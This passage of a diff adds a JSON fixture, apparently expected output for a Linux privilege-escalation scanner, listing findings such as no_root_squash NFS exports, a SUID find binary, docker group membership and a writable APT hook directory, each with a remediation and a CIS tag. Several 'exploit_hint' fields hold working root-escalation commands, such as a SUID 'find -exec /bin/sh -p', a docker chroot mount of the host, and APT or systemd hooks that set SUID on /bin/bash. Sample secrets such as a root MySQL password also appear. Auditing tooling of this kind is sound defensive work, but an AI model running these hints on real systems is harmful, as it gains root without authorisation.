+      "options": "rw,sync,no_root_squash",
+      "has_no_root_squash": true,
+      "has_no_all_squash": false,
+      "is_writable": true,
+      "is_dangerous": true,
+      "risk_summary": "",
+      "remediation": "Replace no_root_squash with root_squash in /etc/exports",
+      "compliance_tag": "CIS-2.2.7"
+    },
+    {
+      "path": "/srv/nfs",
+      "exported_to": "*",
+      "options": "rw,sync,no_root_squash",
+      "has_no_root_squash": true,
+      "has_no_all_squash": false,
+      "is_writable": true,
+      "is_dangerous": true,
+      "risk_summary": "unknown",
+      "remediation": "Replace no_root_squash with root_squash in /etc/exports",
+      "compliance_tag": "CIS-2.2.7"
+    }
+  ],
+  "processes": [
+    {
+      "PID": 1042,
+      "User": "root",
+      "UID": 0,
+      "Command": "/usr/local/bin/backup.sh --token=secret123",
+      "IsDangerous": true,
+      "Reason": "Root process running from writable binary path",
+      "EnvSecrets": [
+        "AWS_SECRET_ACCESS_KEY=AKIA123"
+      ]
+    }
+  ],
+  "sockets": [
+    {
+      "path": "/var/run/custom.sock",
+      "owner": "root",
+      "owner_uid": 0,
+      "permissions": "srwxrwxrwx",
+      "is_writable": true,
+      "is_dangerous": true,
+      "service": "customd",
+      "remediation": "chmod 0660 /var/run/custom.sock",
+      "compliance_tag": "CIS-2.2.1"
+    }
+  ],
+  "sudo_privileges": [
+    {
+      "command": "(ALL) NOPASSWD: /usr/bin/vim",
+      "run_as": "root",
+      "no_password": true,
+      "is_dangerous": true,
+      "has_set_env": false,
+      "has_ld_preload": true,
+      "risk_level": "CRITICAL",
+      "reason": "NOPASSWD GTFOBins sudo rule with LD_PRELOAD",
+      "remediation": "Remove NOPASSWD:/usr/bin/vim from sudoers",
+      "compliance_tag": "CIS-5.3.3"
+    },
+    {
+      "command": "(ALL) NOPASSWD: /usr/bin/vim",
+      "run_as": "root",
+      "no_password": true,
+      "is_dangerous": true,
+      "has_set_env": false,
+      "has_ld_preload": true,
+      "risk_level": "high",
+      "reason": "NOPASSWD GTFOBins sudo rule with LD_PRELOAD",
+      "remediation": "Remove NOPASSWD:/usr/bin/vim from sudoers",
+      "compliance_tag": "CIS-5.3.3"
+    },
+    {
+      "command": "(ALL) NOPASSWD: /usr/bin/vim",
+      "run_as": "root",
+      "no_password": true,
+      "is_dangerous": true,
+      "has_set_env": false,
+      "has_ld_preload": true,
+      "risk_level": "HIGH (confirmed)",
+      "reason": "NOPASSWD GTFOBins sudo rule with LD_PRELOAD",
+      "remediation": "Remove NOPASSWD:/usr/bin/vim from sudoers",
+      "compliance_tag": "CIS-5.3.3"
+    },
+    {
+      "command": "(ALL) NOPASSWD: /usr/bin/vim",
+      "run_as": "root",
+      "no_password": true,
+      "is_dangerous": true,
+      "has_set_env": false,
+      "has_ld_preload": true,
+      "risk_level": "Critical",
+      "reason": "NOPASSWD GTFOBins sudo rule with LD_PRELOAD",
+      "remediation": "Remove NOPASSWD:/usr/bin/vim from sudoers",
+      "compliance_tag": "CIS-5.3.3"
+    },
+    {
+      "command": "(ALL) NOPASSWD: /usr/bin/vim",
+      "run_as": "root",
+      "no_password": true,
+      "is_dangerous": true,
+      "has_set_env": false,
+      "has_ld_preload": true,
+      "risk_level": "",
+      "reason": "NOPASSWD GTFOBins sudo rule with LD_PRELOAD",
+      "remediation": "Remove NOPASSWD:/usr/bin/vim from sudoers",
+      "compliance_tag": "CIS-5.3.3"
+    },
+    {
+      "command": "(ALL) NOPASSWD: /usr/bin/vim",
+      "run_as": "root",
+      "no_password": true,
+      "is_dangerous": true,
+      "has_set_env": false,
+      "has_ld_preload": true,
+      "risk_level": "unknown",
+      "reason": "NOPASSWD GTFOBins sudo rule with LD_PRELOAD",
+      "remediation": "Remove NOPASSWD:/usr/bin/vim from sudoers",
+      "compliance_tag": "CIS-5.3.3"
+    }
+  ],
+  "suid": [
+    {
+      "path": "/usr/bin/find",
+      "is_dangerous": true,
+      "reason": "GTFOBins SUID shell escape",
+      "writable_library_paths": [
+        "/opt/lib"
+      ],
+      "exploit_hint": "find . -exec /bin/sh -p \\;",
+      "remediation": "chmod u-s /usr/bin/find",
+      "compliance_tag": "CIS-6.1.13"
+    }
+  ],
+  "sgid": [
+    {
+      "path": "/usr/bin/wall",
+      "owner_group": "shadow",
+      "is_dangerous": true,
+      "reason": "SGID shadow group binary",
+      "exploit_hint": "wall",
+      "remediation": "chmod g-s /usr/bin/wall",
+      "compliance_tag": "CIS-6.1.14"
+    }
+  ],
+  "vulnerabilities": [
+    {
+      "software": "Kernel",
+      "version": "5.15.0",
+      "full_output": "Linux 5.15.0-generic",
+      "is_dangerous": true,
+      "vulnerabilities": [
+        {
+          "cve": "CVE-2022-0847",
+          "name": "DirtyPipe",
+          "description": "Arbitrary pipe page overwrite",
+          "min_version": [
+            5,
+            8,
+            0
+          ],
+          "max_version": [
+            5,
+            16,
+            10
+          ],
+          "fixed_in": {
+            "ubuntu": "5.15.0-25"
+          },
+          "is_critical": true,
+          "exploit_hint": "dirtypipe /usr/bin/su",
+          "patch_status": "unpatched",
+          "confidence": "high",
+          "severity": "CRITICAL",
+          "remediation": "Update kernel \u003e= 5.16.11",
+          "compliance_tag": "CIS-1.8"
+        },
+        {
+          "cve": "CVE-2021-3156",
+          "name": "Baron Samedit",
+          "description": "Sudo heap overflow",
+          "min_version": [
+            1,
+            8,
+            2
+          ],
+          "max_version": [
+            1,
+            9,
+            5
+          ],
+          "is_critical": true,
+          "patch_status": "likely_patched",
+          "severity": "MEDIUM"
+        }
+      ],
+      "remediation": "Upgrade kernel",
+      "compliance_tag": "CIS-1.8"
+    }
+  ],
+  "writeable": [
+    {
+      "path": "/usr/local/bin/backup.sh",
+      "owner": "root",
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "script",
+      "risk_level": "CRITICAL",
+      "reason": "World-writable root script",
+      "remediation": "chmod 0755 /usr/local/bin/backup.sh",
+      "compliance_tag": "CIS-6.1.10"
+    },
+    {
+      "path": "/usr/local/bin/backup.sh",
+      "owner": "root",
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "script",
+      "risk_level": "high",
+      "reason": "World-writable root script",
+      "remediation": "chmod 0755 /usr/local/bin/backup.sh",
+      "compliance_tag": "CIS-6.1.10"
+    },
+    {
+      "path": "/usr/local/bin/backup.sh",
+      "owner": "root",
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "script",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "World-writable root script",
+      "remediation": "chmod 0755 /usr/local/bin/backup.sh",
+      "compliance_tag": "CIS-6.1.10"
+    },
+    {
+      "path": "/usr/local/bin/backup.sh",
+      "owner": "root",
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "script",
+      "risk_level": "Critical",
+      "reason": "World-writable root script",
+      "remediation": "chmod 0755 /usr/local/bin/backup.sh",
+      "compliance_tag": "CIS-6.1.10"
+    },
+    {
+      "path": "/usr/local/bin/backup.sh",
+      "owner": "root",
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "script",
+      "risk_level": "",
+      "reason": "World-writable root script",
+      "remediation": "chmod 0755 /usr/local/bin/backup.sh",
+      "compliance_tag": "CIS-6.1.10"
+    },
+    {
+      "path": "/usr/local/bin/backup.sh",
+      "owner": "root",
+      "current_user_owns": false,
+      "is_executable": true,
+      "is_dangerous": true,
+      "type": "script",
+      "risk_level": "unknown",
+      "reason": "World-writable root script",
+      "remediation": "chmod 0755 /usr/local/bin/backup.sh",
+      "compliance_tag": "CIS-6.1.10"
+    }
+  ],
+  "systemd_timers": [
+    {
+      "path": "/etc/systemd/system/cleanup.timer",
+      "service_name": "cleanup.service",
+      "is_dangerous": true,
+      "reason": "Writable systemd timer unit",
+      "remediation": "chmod 0644 /etc/systemd/system/cleanup.timer",
+      "compliance_tag": "CIS-5.1.8"
+    }
+  ],
+  "groups": [
+    {
+      "group_name": "docker",
+      "is_dangerous": true,
+      "reason": "User belongs to root-equivalent docker group",
+      "exploit_hint": "docker run -v /:/mnt --rm -it alpine chroot /mnt sh",
+      "remediation": "gpasswd -d tester docker",
+      "compliance_tag": "CIS-Docker-1.1"
+    }
+  ],
+  "path_hijack": [
+    {
+      "directory": "/usr/local/games",
+      "is_writeable": true,
+      "is_empty": false,
+      "is_dot": false,
+      "is_dangerous": true,
+      "reason": "Writable directory in system PATH",
+      "remediation": "chmod 0755 /usr/local/games",
+      "compliance_tag": "CIS-6.2.6"
+    }
+  ],
+  "ssh_keys": [
+    {
+      "path": "/root/.ssh/authorized_keys",
+      "type": "WritableAuthorizedKeys",
+      "target_user": "root",
+      "is_dangerous": true,
+      "reason": "Root authorized_keys is world-writable",
+      "preview": "ssh-ed25519 AAAA...",
+      "remediation": "chmod 0600 /root/.ssh/authorized_keys",
+      "compliance_tag": "CIS-5.2.1"
+    }
+  ],
+  "ptrace_scope": {
+    "Scope": 0,
+    "IsDangerous": true,
+    "Reason": "kernel.yama.ptrace_scope is 0 (classic ptrace permissions)"
+  },
+  "container_escape": [
+    {
+      "vector": "PrivilegedContainer",
+      "is_dangerous": true,
+      "reason": "Container running with CAP_SYS_ADMIN and host /dev",
+      "remediation": "Drop --privileged flag",
+      "compliance_tag": "CIS-Docker-5.4"
+    }
+  ],
+  "dbus_policy": [
+    {
+      "config_file": "/etc/dbus-1/system.d/org.custom.conf",
+      "service_name": "org.custom.Admin",
+      "risk_level": "CRITICAL",
+      "is_dangerous": true,
+      "service_running": true,
+      "allow_rules": [
+        "\u003callow send_destination=\"org.custom.Admin\"/\u003e"
+      ],
+      "exploit_hint": "dbus-send --system --dest=org.custom.Admin",
+      "cve_note": "Unrestricted D-Bus allow rule",
+      "reason": "Wildcard D-Bus policy allows any local user to invoke root methods",
+      "remediation": "Restrict D-Bus policy context to root",
+      "compliance_tag": "CIS-2.2.1"
+    },
+    {
+      "config_file": "/etc/dbus-1/system.d/org.custom.conf",
+      "service_name": "org.custom.Admin",
+      "risk_level": "high",
+      "is_dangerous": true,
+      "service_running": true,
+      "allow_rules": [
+        "\u003callow send_destination=\"org.custom.Admin\"/\u003e"
+      ],
+      "exploit_hint": "dbus-send --system --dest=org.custom.Admin",
+      "cve_note": "Unrestricted D-Bus allow rule",
+      "reason": "Wildcard D-Bus policy allows any local user to invoke root methods",
+      "remediation": "Restrict D-Bus policy context to root",
+      "compliance_tag": "CIS-2.2.1"
+    },
+    {
+      "config_file": "/etc/dbus-1/system.d/org.custom.conf",
+      "service_name": "org.custom.Admin",
+      "risk_level": "HIGH (confirmed)",
+      "is_dangerous": true,
+      "service_running": true,
+      "allow_rules": [
+        "\u003callow send_destination=\"org.custom.Admin\"/\u003e"
+      ],
+      "exploit_hint": "dbus-send --system --dest=org.custom.Admin",
+      "cve_note": "Unrestricted D-Bus allow rule",
+      "reason": "Wildcard D-Bus policy allows any local user to invoke root methods",
+      "remediation": "Restrict D-Bus policy context to root",
+      "compliance_tag": "CIS-2.2.1"
+    },
+    {
+      "config_file": "/etc/dbus-1/system.d/org.custom.conf",
+      "service_name": "org.custom.Admin",
+      "risk_level": "Critical",
+      "is_dangerous": true,
+      "service_running": true,
+      "allow_rules": [
+        "\u003callow send_destination=\"org.custom.Admin\"/\u003e"
+      ],
+      "exploit_hint": "dbus-send --system --dest=org.custom.Admin",
+      "cve_note": "Unrestricted D-Bus allow rule",
+      "reason": "Wildcard D-Bus policy allows any local user to invoke root methods",
+      "remediation": "Restrict D-Bus policy context to root",
+      "compliance_tag": "CIS-2.2.1"
+    },
+    {
+      "config_file": "/etc/dbus-1/system.d/org.custom.conf",
+      "service_name": "org.custom.Admin",
+      "risk_level": "",
+      "is_dangerous": true,
+      "service_running": true,
+      "allow_rules": [
+        "\u003callow send_destination=\"org.custom.Admin\"/\u003e"
+      ],
+      "exploit_hint": "dbus-send --system --dest=org.custom.Admin",
+      "cve_note": "Unrestricted D-Bus allow rule",
+      "reason": "Wildcard D-Bus policy allows any local user to invoke root methods",
+      "remediation": "Restrict D-Bus policy context to root",
+      "compliance_tag": "CIS-2.2.1"
+    },
+    {
+      "config_file": "/etc/dbus-1/system.d/org.custom.conf",
+      "service_name": "org.custom.Admin",
+      "risk_level": "unknown",
+      "is_dangerous": true,
+      "service_running": true,
+      "allow_rules": [
+        "\u003callow send_destination=\"org.custom.Admin\"/\u003e"
+      ],
+      "exploit_hint": "dbus-send --system --dest=org.custom.Admin",
+      "cve_note": "Unrestricted D-Bus allow rule",
+      "reason": "Wildcard D-Bus policy allows any local user to invoke root methods",
+      "remediation": "Restrict D-Bus policy context to root",
+      "compliance_tag": "CIS-2.2.1"
+    }
+  ],
+  "services": [
+    {
+      "service_name": "redis-server",
+      "port": 6379,
+      "is_dangerous": true,
+      "reason": "Unauthenticated local Redis service running as root",
+      "exploit_hint": "redis-cli config set dir /root/.ssh",
+      "remediation": "Configure requirepass in redis.conf",
+      "compliance_tag": "CIS-2.2.1"
+    }
+  ],
+  "packages": [
+    {
+      "name": "apt-hook",
+      "path": "/etc/apt/apt.conf.d",
+      "risk_level": "CRITICAL",
+      "is_dangerous": true,
+      "reason": "Writable APT hook directory",
+      "exploit_hint": "echo 'APT::Update::Pre-Invoke {\"chmod +s /bin/bash\";};' \u003e /etc/apt/apt.conf.d/99pwn",
+      "is_hook_dir": true,
+      "remediation": "chmod 0755 /etc/apt/apt.conf.d",
+      "compliance_tag": "CIS-1.2.1"
+    },
+    {
+      "name": "apt-hook",
+      "path": "/etc/apt/apt.conf.d",
+      "risk_level": "high",
+      "is_dangerous": true,
+      "reason": "Writable APT hook directory",
+      "exploit_hint": "echo 'APT::Update::Pre-Invoke {\"chmod +s /bin/bash\";};' \u003e /etc/apt/apt.conf.d/99pwn",
+      "is_hook_dir": true,
+      "remediation": "chmod 0755 /etc/apt/apt.conf.d",
+      "compliance_tag": "CIS-1.2.1"
+    },
+    {
+      "name": "apt-hook",
+      "path": "/etc/apt/apt.conf.d",
+      "risk_level": "HIGH (confirmed)",
+      "is_dangerous": true,
+      "reason": "Writable APT hook directory",
+      "exploit_hint": "echo 'APT::Update::Pre-Invoke {\"chmod +s /bin/bash\";};' \u003e /etc/apt/apt.conf.d/99pwn",
+      "is_hook_dir": true,
+      "remediation": "chmod 0755 /etc/apt/apt.conf.d",
+      "compliance_tag": "CIS-1.2.1"
+    },
+    {
+      "name": "apt-hook",
+      "path": "/etc/apt/apt.conf.d",
+      "risk_level": "Critical",
+      "is_dangerous": true,
+      "reason": "Writable APT hook directory",
+      "exploit_hint": "echo 'APT::Update::Pre-Invoke {\"chmod +s /bin/bash\";};' \u003e /etc/apt/apt.conf.d/99pwn",
+      "is_hook_dir": true,
+      "remediation": "chmod 0755 /etc/apt/apt.conf.d",
+      "compliance_tag": "CIS-1.2.1"
+    },
+    {
+      "name": "apt-hook",
+      "path": "/etc/apt/apt.conf.d",
+      "is_dangerous": true,
+      "reason": "Writable APT hook directory",
+      "exploit_hint": "echo 'APT::Update::Pre-Invoke {\"chmod +s /bin/bash\";};' \u003e /etc/apt/apt.conf.d/99pwn",
+      "is_hook_dir": true,
+      "remediation": "chmod 0755 /etc/apt/apt.conf.d",
+      "compliance_tag": "CIS-1.2.1"
+    },
+    {
+      "name": "apt-hook",
+      "path": "/etc/apt/apt.conf.d",
+      "risk_level": "unknown",
+      "is_dangerous": true,
+      "reason": "Writable APT hook directory",
+      "exploit_hint": "echo 'APT::Update::Pre-Invoke {\"chmod +s /bin/bash\";};' \u003e /etc/apt/apt.conf.d/99pwn",
+      "is_hook_dir": true,
+      "remediation": "chmod 0755 /etc/apt/apt.conf.d",
+      "compliance_tag": "CIS-1.2.1"
+    }
+  ],
+  "session_hijack": [
+    {
+      "path": "/tmp/tmux-0/default",
+      "target_user": "root",
+      "is_dangerous": true,
+      "reason": "World-writable root tmux socket",
+      "remediation": "chmod 0700 /tmp/tmux-0",
+      "compliance_tag": "CIS-6.1.10"
+    }
+  ],
+  "kernel_config": [
+    {
+      "config_key": "CONFIG_STRICT_DEVMEM",
+      "value": "n",
+      "risk_level": "HIGH",
+      "is_dangerous": true,
+      "reason": "Unrestricted /dev/mem access enabled",
+      "remediation": "Enable CONFIG_STRICT_DEVMEM=y",
+      "compliance_tag": "CIS-1.5.1"
+    },
+    {
+      "config_key": "CONFIG_STRICT_DEVMEM",
+      "value": "n",
+      "risk_level": "high",
+      "is_dangerous": true,
+      "reason": "Unrestricted /dev/mem access enabled",
+      "remediation": "Enable CONFIG_STRICT_DEVMEM=y",
+      "compliance_tag": "CIS-1.5.1"
+    },
+    {
+      "config_key": "CONFIG_STRICT_DEVMEM",
+      "value": "n",
+      "risk_level": "HIGH (confirmed)",
+      "is_dangerous": true,
+      "reason": "Unrestricted /dev/mem access enabled",
+      "remediation": "Enable CONFIG_STRICT_DEVMEM=y",
+      "compliance_tag": "CIS-1.5.1"
+    },
+    {
+      "config_key": "CONFIG_STRICT_DEVMEM",
+      "value": "n",
+      "risk_level": "Critical",
+      "is_dangerous": true,
+      "reason": "Unrestricted /dev/mem access enabled",
+      "remediation": "Enable CONFIG_STRICT_DEVMEM=y",
+      "compliance_tag": "CIS-1.5.1"
+    },
+    {
+      "config_key": "CONFIG_STRICT_DEVMEM",
+      "value": "n",
+      "risk_level": "",
+      "is_dangerous": true,
+      "reason": "Unrestricted /dev/mem access enabled",
+      "remediation": "Enable CONFIG_STRICT_DEVMEM=y",
+      "compliance_tag": "CIS-1.5.1"
+    },
+    {
+      "config_key": "CONFIG_STRICT_DEVMEM",
+      "value": "n",
+      "risk_level": "unknown",
+      "is_dangerous": true,
+      "reason": "Unrestricted /dev/mem access enabled",
+      "remediation": "Enable CONFIG_STRICT_DEVMEM=y",
+      "compliance_tag": "CIS-1.5.1"
+    }
+  ],
+  "polkit_rules": [
+    {
+      "file_path": "/etc/polkit-1/rules.d/10-admin.rules",
+      "action": "*",
+      "authorized": "polkit.Result.YES",
+      "is_dangerous": true,
+      "reason": "Polkit rule grants unconditional YES to all actions",
+      "remediation": "Restrict polkit rule subject group",
+      "compliance_tag": "CIS-5.3.1"
+    }
+  ],
+  "history_secrets": [
+    {
+      "user": "tester",
+      "history_file": "/home/tester/.bash_history",
+      "line_number": 12,
+      "command": "mysql -u root -pMyRootPass123",
+      "risk_level": "HIGH",
+      "reason": "Inline password in shell history",
+      "remediation": "Clear ~/.bash_history and use config files",
+      "compliance_tag": "CIS-6.2.10"
+    },
+    {
+      "user": "tester",
+      "history_file": "/home/tester/.bash_history",
+      "line_number": 12,
+      "command": "mysql -u root -pMyRootPass123",
+      "risk_level": "high",
+      "reason": "Inline password in shell history",
+      "remediation": "Clear ~/.bash_history and use config files",
+      "compliance_tag": "CIS-6.2.10"
+    },
+    {
+      "user": "tester",
+      "history_file": "/home/tester/.bash_history",
+      "line_number": 12,
+      "command": "mysql -u root -pMyRootPass123",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Inline password in shell history",
+      "remediation": "Clear ~/.bash_history and use config files",
+      "compliance_tag": "CIS-6.2.10"
+    },
+    {
+      "user": "tester",
+      "history_file": "/home/tester/.bash_history",
+      "line_number": 12,
+      "command": "mysql -u root -pMyRootPass123",
+      "risk_level": "Critical",
+      "reason": "Inline password in shell history",
+      "remediation": "Clear ~/.bash_history and use config files",
+      "compliance_tag": "CIS-6.2.10"
+    },
+    {
+      "user": "tester",
+      "history_file": "/home/tester/.bash_history",
+      "line_number": 12,
+      "command": "mysql -u root -pMyRootPass123",
+      "risk_level": "",
+      "reason": "Inline password in shell history",
+      "remediation": "Clear ~/.bash_history and use config files",
+      "compliance_tag": "CIS-6.2.10"
+    },
+    {
+      "user": "tester",
+      "history_file": "/home/tester/.bash_history",
+      "line_number": 12,
+      "command": "mysql -u root -pMyRootPass123",
+      "risk_level": "unknown",
+      "reason": "Inline password in shell history",
+      "remediation": "Clear ~/.bash_history and use config files",
+      "compliance_tag": "CIS-6.2.10"
+    }
+  ],
+  "xauthority": [
+    {
+      "path": "/root/.Xauthority",
+      "target_user": "root",
+      "is_dangerous": true,
+      "reason": "Readable root XAuthority cookie file",
+      "remediation": "chmod 0600 /root/.Xauthority",
+      "compliance_tag": "CIS-6.1.10"
+    }
+  ],
+  "logrotate": [
+    {
+      "config_path": "/etc/logrotate.d/app",
+      "is_writable": true,
+      "postrotate_paths": [
+        "/usr/local/bin/rotate.sh"
+      ],
+      "risk_level": "CRITICAL",
+      "reason": "Writable logrotate configuration",
+      "remediation": "chmod 0644 /etc/logrotate.d/app",
+      "compliance_tag": "CIS-4.3"
+    },
+    {
+      "config_path": "/etc/logrotate.d/app",
+      "is_writable": true,
+      "postrotate_paths": [
+        "/usr/local/bin/rotate.sh"
+      ],
+      "risk_level": "high",
+      "reason": "Writable logrotate configuration",
+      "remediation": "chmod 0644 /etc/logrotate.d/app",
+      "compliance_tag": "CIS-4.3"
+    },
+    {
+      "config_path": "/etc/logrotate.d/app",
+      "is_writable": true,
+      "postrotate_paths": [
+        "/usr/local/bin/rotate.sh"
+      ],
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Writable logrotate configuration",
+      "remediation": "chmod 0644 /etc/logrotate.d/app",
+      "compliance_tag": "CIS-4.3"
+    },
+    {
+      "config_path": "/etc/logrotate.d/app",
+      "is_writable": true,
+      "postrotate_paths": [
+        "/usr/local/bin/rotate.sh"
+      ],
+      "risk_level": "Critical",
+      "reason": "Writable logrotate configuration",
+      "remediation": "chmod 0644 /etc/logrotate.d/app",
+      "compliance_tag": "CIS-4.3"
+    },
+    {
+      "config_path": "/etc/logrotate.d/app",
+      "is_writable": true,
+      "postrotate_paths": [
+        "/usr/local/bin/rotate.sh"
+      ],
+      "risk_level": "",
+      "reason": "Writable logrotate configuration",
+      "remediation": "chmod 0644 /etc/logrotate.d/app",
+      "compliance_tag": "CIS-4.3"
+    },
+    {
+      "config_path": "/etc/logrotate.d/app",
+      "is_writable": true,
+      "postrotate_paths": [
+        "/usr/local/bin/rotate.sh"
+      ],
+      "risk_level": "unknown",
+      "reason": "Writable logrotate configuration",
+      "remediation": "chmod 0644 /etc/logrotate.d/app",
+      "compliance_tag": "CIS-4.3"
+    }
+  ],
+  "env_file_results": [
+    {
+      "service_file": "/etc/systemd/system/app.service",
+      "service_name": "app.service",
+      "env_file_path": "/etc/default/app",
+      "is_writable": true,
+      "injection_type": "LD_PRELOAD",
+      "risk_level": "CRITICAL",
+      "reason": "Writable systemd EnvironmentFile",
+      "remediation": "chmod 0640 /etc/default/app",
+      "compliance_tag": "CIS-5.1.8"
+    },
+    {
+      "service_file": "/etc/systemd/system/app.service",
+      "service_name": "app.service",
+      "env_file_path": "/etc/default/app",
+      "is_writable": true,
+      "injection_type": "LD_PRELOAD",
+      "risk_level": "high",
+      "reason": "Writable systemd EnvironmentFile",
+      "remediation": "chmod 0640 /etc/default/app",
+      "compliance_tag": "CIS-5.1.8"
+    },
+    {
+      "service_file": "/etc/systemd/system/app.service",
+      "service_name": "app.service",
+      "env_file_path": "/etc/default/app",
+      "is_writable": true,
+      "injection_type": "LD_PRELOAD",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Writable systemd EnvironmentFile",
+      "remediation": "chmod 0640 /etc/default/app",
+      "compliance_tag": "CIS-5.1.8"
+    },
+    {
+      "service_file": "/etc/systemd/system/app.service",
+      "service_name": "app.service",
+      "env_file_path": "/etc/default/app",
+      "is_writable": true,
+      "injection_type": "LD_PRELOAD",
+      "risk_level": "Critical",
+      "reason": "Writable systemd EnvironmentFile",
+      "remediation": "chmod 0640 /etc/default/app",
+      "compliance_tag": "CIS-5.1.8"
+    },
+    {
+      "service_file": "/etc/systemd/system/app.service",
+      "service_name": "app.service",
+      "env_file_path": "/etc/default/app",
+      "is_writable": true,
+      "injection_type": "LD_PRELOAD",
+      "risk_level": "",
+      "reason": "Writable systemd EnvironmentFile",
+      "remediation": "chmod 0640 /etc/default/app",
+      "compliance_tag": "CIS-5.1.8"
+    },
+    {
+      "service_file": "/etc/systemd/system/app.service",
+      "service_name": "app.service",
+      "env_file_path": "/etc/default/app",
+      "is_writable": true,
+      "injection_type": "LD_PRELOAD",
+      "risk_level": "unknown",
+      "reason": "Writable systemd EnvironmentFile",
+      "remediation": "chmod 0640 /etc/default/app",
+      "compliance_tag": "CIS-5.1.8"
+    }
+  ],
+  "pam_results": [
+    {
+      "path": "/etc/pam.d/common-auth",
+      "type": "pam_exec",
+      "risk_level": "CRITICAL",
+      "reason": "pam_exec invokes writable script /usr/local/bin/auth.sh",
+      "exploit_hint": "su -",
+      "remediation": "chmod 0755 /usr/local/bin/auth.sh",
+      "compliance_tag": "CIS-5.4.1",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/pam.d/common-auth",
+      "type": "pam_exec",
+      "risk_level": "high",
+      "reason": "pam_exec invokes writable script /usr/local/bin/auth.sh",
+      "exploit_hint": "su -",
+      "remediation": "chmod 0755 /usr/local/bin/auth.sh",
+      "compliance_tag": "CIS-5.4.1",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/pam.d/common-auth",
+      "type": "pam_exec",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "pam_exec invokes writable script /usr/local/bin/auth.sh",
+      "exploit_hint": "su -",
+      "remediation": "chmod 0755 /usr/local/bin/auth.sh",
+      "compliance_tag": "CIS-5.4.1",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/pam.d/common-auth",
+      "type": "pam_exec",
+      "risk_level": "Critical",
+      "reason": "pam_exec invokes writable script /usr/local/bin/auth.sh",
+      "exploit_hint": "su -",
+      "remediation": "chmod 0755 /usr/local/bin/auth.sh",
+      "compliance_tag": "CIS-5.4.1",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/pam.d/common-auth",
+      "type": "pam_exec",
+      "risk_level": "",
+      "reason": "pam_exec invokes writable script /usr/local/bin/auth.sh",
+      "exploit_hint": "su -",
+      "remediation": "chmod 0755 /usr/local/bin/auth.sh",
+      "compliance_tag": "CIS-5.4.1",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/pam.d/common-auth",
+      "type": "pam_exec",
+      "risk_level": "unknown",
+      "reason": "pam_exec invokes writable script /usr/local/bin/auth.sh",
+      "exploit_hint": "su -",
+      "remediation": "chmod 0755 /usr/local/bin/auth.sh",
+      "compliance_tag": "CIS-5.4.1",
+      "is_dangerous": true
+    }
+  ],
+  "sysctl_results": [
+    {
+      "key": "kernel.unprivileged_userns_clone",
+      "current_value": "1",
+      "expected_val": "0",
+      "risk_level": "HIGH",
+      "reason": "Unprivileged user namespaces enabled",
+      "exploit_hint": "unshare -U -r",
+      "remediation": "sysctl -w kernel.unprivileged_userns_clone=0",
+      "compliance_tag": "CIS-1.5.4",
+      "is_dangerous": true
+    },
+    {
+      "key": "kernel.unprivileged_userns_clone",
+      "current_value": "1",
+      "expected_val": "0",
+      "risk_level": "high",
+      "reason": "Unprivileged user namespaces enabled",
+      "exploit_hint": "unshare -U -r",
+      "remediation": "sysctl -w kernel.unprivileged_userns_clone=0",
+      "compliance_tag": "CIS-1.5.4",
+      "is_dangerous": true
+    },
+    {
+      "key": "kernel.unprivileged_userns_clone",
+      "current_value": "1",
+      "expected_val": "0",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Unprivileged user namespaces enabled",
+      "exploit_hint": "unshare -U -r",
+      "remediation": "sysctl -w kernel.unprivileged_userns_clone=0",
+      "compliance_tag": "CIS-1.5.4",
+      "is_dangerous": true
+    },
+    {
+      "key": "kernel.unprivileged_userns_clone",
+      "current_value": "1",
+      "expected_val": "0",
+      "risk_level": "Critical",
+      "reason": "Unprivileged user namespaces enabled",
+      "exploit_hint": "unshare -U -r",
+      "remediation": "sysctl -w kernel.unprivileged_userns_clone=0",
+      "compliance_tag": "CIS-1.5.4",
+      "is_dangerous": true
+    },
+    {
+      "key": "kernel.unprivileged_userns_clone",
+      "current_value": "1",
+      "expected_val": "0",
+      "risk_level": "",
+      "reason": "Unprivileged user namespaces enabled",
+      "exploit_hint": "unshare -U -r",
+      "remediation": "sysctl -w kernel.unprivileged_userns_clone=0",
+      "compliance_tag": "CIS-1.5.4",
+      "is_dangerous": true
+    },
+    {
+      "key": "kernel.unprivileged_userns_clone",
+      "current_value": "1",
+      "expected_val": "0",
+      "risk_level": "unknown",
+      "reason": "Unprivileged user namespaces enabled",
+      "exploit_hint": "unshare -U -r",
+      "remediation": "sysctl -w kernel.unprivileged_userns_clone=0",
+      "compliance_tag": "CIS-1.5.4",
+      "is_dangerous": true
+    }
+  ],
+  "systemd_overrides": [
+    {
+      "path": "/etc/systemd/system/ssh.service.d/override.conf",
+      "service_name": "ssh.service",
+      "type": "WritableDropIn",
+      "risk_level": "CRITICAL",
+      "reason": "Writable systemd drop-in override",
+      "exploit_hint": "Add ExecStartPre=/bin/chmod +s /bin/bash",
+      "remediation": "chmod 0644 /etc/systemd/system/ssh.service.d/override.conf",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/systemd/system/ssh.service.d/override.conf",
+      "service_name": "ssh.service",
+      "type": "WritableDropIn",
+      "risk_level": "high",
+      "reason": "Writable systemd drop-in override",
+      "exploit_hint": "Add ExecStartPre=/bin/chmod +s /bin/bash",
+      "remediation": "chmod 0644 /etc/systemd/system/ssh.service.d/override.conf",
+      "compliance_tag": "CIS-5.1.8",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/systemd/system/ssh.service.d/override.conf",
+      "service_name": "ssh.service",
+      "type": "WritableDropIn",
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Writable systemd drop-in override",
+      "exploit_hint": "Add ExecStartPre=/bin/chmod +s /bin/bash",
